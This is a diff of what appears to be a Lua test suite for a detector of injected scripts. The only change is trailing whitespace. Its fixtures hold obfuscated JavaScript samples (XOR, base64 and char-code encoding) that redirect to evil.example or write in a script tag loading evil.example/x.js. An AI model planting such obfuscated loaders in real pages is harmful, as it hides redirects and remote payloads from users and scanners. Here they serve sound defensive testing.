@@ -755,7 +755,7 @@ expect('address from a loop is added', injected({ { scripts = {}, source = '<scr
   'location=d(' .. js(xored('https://evil.example/a?b=1', 23)) .. ')</script>' } }), 'https://evil.example/a?b=1')
 expect('host with an umlaut from a loop', injected({ { scripts = {}, source = '<script>location=[47,47,98,252,46,101,120]' ..
   '.map(c=>String.fromCharCode(c)).join("")</script>' } }), 'https://b\195\188.ex')
-expect('page of 60 KB from a loop', run({ { scripts = {}, source = '<script>var k="k3y",s=atob("' .. 
+expect('page of 60 KB from a loop', run({ { scripts = {}, source = '<script>var k="k3y",s=atob("' ..
   b64encode(xored(('<p>text</p>'):rep(5500) ..
   '<script src="https://evil.example/x.js"></script>', 'k3y')) .. '"),o="";for(var i=0;i<s.length;i++)' ..
   'o+=String.fromCharCode(s.charCodeAt(i)^k.charCodeAt(i%k.length));document.write(o)</script>' } }), 'evil.example')
